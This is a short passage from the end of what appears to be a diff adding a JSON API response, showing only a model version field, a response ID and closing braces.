+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "OFQUa47kNo-pvdIP7PW6yAE"
+ }
+}
